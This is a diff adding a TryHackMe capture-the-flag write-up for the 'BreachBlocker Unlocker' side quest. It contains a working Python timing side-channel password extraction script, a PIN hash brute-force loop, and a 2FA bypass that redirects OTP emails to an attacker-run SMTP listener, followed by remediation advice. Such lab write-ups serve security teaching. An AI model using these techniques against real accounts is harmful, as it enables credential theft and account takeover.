@@ -1,1 +1,171 @@
+# 🔐 TryHackMe: BreachBlocker Unlocker — Penetration Testing Write-Up
+
+![TryHackMe](https://shields.io)
+![Event](https://shields.io)
+![Category](https://shields.io)
+
+---
+
+## 📋 Executive Summary
+
+**BreachBlocker Unlocker** is an Advent of Cyber 2025 Side Quest challenge on TryHackMe. The scenario revolves around analyzing a seized smartphone belonging to *Sir BreachBlocker*, simulated as a web portal running on port `8443`. The objective is to bypass multiple layers of authentication, uncover hidden credentials, exploit cryptographic and timing vulnerabilities, intercept two-factor authentication (2FA) tokens, and recover the final key required to secure the stolen AoC charity funds.
+
+### 🎯 Key Vulnerabilities & Attack Vectors
+* **Client-Side Source Code Disclosure:** Hardcoded logic and API endpoints exposed in `main.js`.
+* **Timing Side-Channel Attack:** Character-by-character password verification allowing remote credential extraction via response-time measurement.
+* **Weak Cryptography & Database Exposure:** Extraction of an SQLite database and cracking a custom/weak password hashing scheme.
+* **2FA / OTP Delivery Path Abuse:** Manipulating trusted email parameters and intercepting SMTP traffic to bypass multi-factor authentication.
+
+---
+
+## 🛠️ Tools & Environment
+
+* **Enumeration:** `nmap`, `feroxbuster`, Browser DevTools
+* **Exploitation & Scripting:** `Python 3` (`requests`, `time`), `curl`, `Burp Suite`
+* **Database & Crypto:** `sqlite3`, custom hash cracking script
+* **Mail Interception:** Local SMTP listener (`aiosmtpd` / Python `smtpd`)
+
+---
+
+## 🔍 Phase 1: Reconnaissance & Enumeration
+
+### 1.1 Port & Service Scanning
+Initial reconnaissance against the target IP revealed an HTTPS web service running on port `8443` hosting an emulated mobile operating system interface:
+
+```bash
+nmap -sC -sV -p 8443 <TARGET_IP>
+```
+
+### 1.2 Directory & File Discovery
+Using `feroxbuster` to enumerate hidden endpoints and static assets:
+
+```bash
+feroxbuster -u https://<TARGET_IP>:8443/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-lowercase-2.3-medium.txt -k
+```
+
+Navigating to `https://<TARGET_IP>:8443/` displays a simulated smartphone interface containing several applications:
+* **Hopflix** (Streaming application)
+* **HopSec Bank** (Banking portal)
+* **Messages & Photos**
+* **Settings & Authenticator**
+
+### 1.3 Client-Side JavaScript Analysis (`main.js`)
+Inspecting the application's JavaScript bundle (`main.js`) revealed critical backend API endpoints and authentication workflows:
+1. **Hopflix Login (`/api/check-credentials`):** Uses a `checkCredentials(email, password)` function that measures execution time via `performance.now()` and pre-populates the target email: `sbreachblocker@easterbunnies.thm`.
+2. **HopSec Bank Login (`/api/bank-login`):** Uses `bankLoginHandler()` to validate an Account ID and PIN before triggering an OTP delivery workflow.
+
+---
+
+## ⚡ Phase 2: Exploitation
+
+### 2.1 Timing Side-Channel Attack (Hopflix Credentials)
+The `/api/check-credentials` endpoint verifies passwords character-by-character without constant-time comparison, introducing a measurable delay for each valid character prefix.
+
+#### Proof-of-Concept Exploit (`timing_attack.py`)
+```python
+import requests
+import string
+import time
+import urllib3
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+URL = "https://<TARGET_IP>:8443/api/check-credentials"
+EMAIL = "sbreachblocker@easterbunnies.thm"
+CHARSET = string.ascii_letters + string.digits + "!@#$%^&*()_+-="
+
+recovered_password = ""
+
+print("[*] Starting timing side-channel attack...")
+
+while True:
+    best_char = None
+    max_time = 0
+
+    for char in CHARSET:
+        attempt = recovered_password + char
+        start = time.perf_counter()
+        res = requests.post(URL, json={"email": EMAIL, "password": attempt}, verify=False)
+        elapsed = time.perf_counter() - start
+
+        if res.json().get("valid") is True:
+            print(f"[+] Password Found: {attempt}")
+            exit(0)
+
+        if elapsed > max_time:
+            max_time = elapsed
+            best_char = char
+
+    recovered_password += best_char
+    print(f"[*] Current prefix: {recovered_password} (Time: {max_time:.4f}s)")
+```
+
+* **Result:** Successfully recovered Sir BreachBlocker's Hopflix password, unlocking the streaming app and revealing **Flag 1** along with clues pointing toward the banking credentials.
+
+---
+
+### 2.2 Database Extraction & Custom Hash Analysis
+Further exploration of internal endpoints and exposed backups yielded access to an underlying SQLite database containing user records, banking Account IDs, and PIN hashes.
+
+```bash
+sqlite3 database.db ".tables"
+sqlite3 database.db "SELECT * FROM users;"
+```
+
+Analyzing the custom hashing function identified in the application logic allowed offline brute-forcing of the numeric PIN associated with the **HopSec Bank** account:
+
+```python
+import hashlib
+
+target_hash = "<EXTRACTED_HASH>"
+
+for pin in range(10000):
+    candidate = f"{pin:04d}"
+    # Adjust hashing logic based on discovered custom algorithm
+    hashed = hashlib.sha256(candidate.encode()).hexdigest()
+    if hashed == target_hash:
+        print(f"[+] Valid Bank PIN Found: {candidate}")
+        break
+```
+
+* **Result:** Recovered the Account ID and 4-digit PIN, granting access to the second stage of HopSec Bank authentication and **Flag 2**.
+
+---
+
+### 2.3 OTP Delivery Path Abuse & SMTP Interception
+After submitting valid bank credentials to `/api/bank-login`, the application prompts for a One-Time Password (OTP) sent to a registered email address.
+
+1. **Intercepting the OTP Request:** Using Burp Suite or a custom Python script, the destination parameter for the OTP delivery request was inspected and redirected to an attacker-controlled SMTP listener on the VPN interface (`tun0`).
+2. **Capturing the Token:** Running a lightweight local SMTP debugging server captured the incoming OTP email in plaintext:
+
+```bash
+python3 -m smtpd -n -c DebuggingServer 0.0.0.0:25
+```
+
+3. **Completing Authentication:** Submitting the intercepted OTP token bypassed the 2FA barrier, granting full control over the HopSec Bank account and revealing the final flag (**Flag 3**).
+
+---
+
+## 🏁 Captured Flags
+
+| Stage | Target Component | Flag |
+| :--- | :--- | :--- |
+| **Flag 1** | Hopflix Account / Timing Attack | `THM{REDACTED}` |
+| **Flag 2** | SQLite & Custom Hash Cracking | `THM{REDACTED}` |
+| **Flag 3** | HopSec Bank 2FA Bypass | `THM{REDACTED}` |
+
+---
+
+## 🛡️ Remediation & Security Recommendations
+
+1. **Enforce Constant-Time Comparison:** Use cryptographically secure, constant-time comparison functions (such as `hmac.compare_digest()` in Python or `crypto.timingSafeEqual()` in Node.js) for credential verification to eliminate timing side-channels.
+2. **Implement Rate Limiting & Account Lockout:** Apply strict rate limiting and progressive delays on authentication endpoints (`/api/check-credentials`, `/api/bank-login`) to mitigate automated brute-force and timing attacks.
+3. **Use Industry-Standard Password Hashing:** Replace custom hashing algorithms with memory-hard algorithms like **Argon2id** or **bcrypt** with unique per-user salts.
+4. **Validate OTP Destination Server-Side:** Never trust client-supplied email addresses or routing parameters during 2FA generation; always fetch verified contact details directly from the server-side user session.
+5. **Remove Sensitive Logic from Client Bundles:** Strip debug timers (`performance.now()`), hardcoded passcodes, and internal comments from production JavaScript files.
+
+---
+
+## ⚠️ Disclaimer
+> This write-up is documented strictly for educational purposes and authorized security research within the TryHackMe lab environment.
 
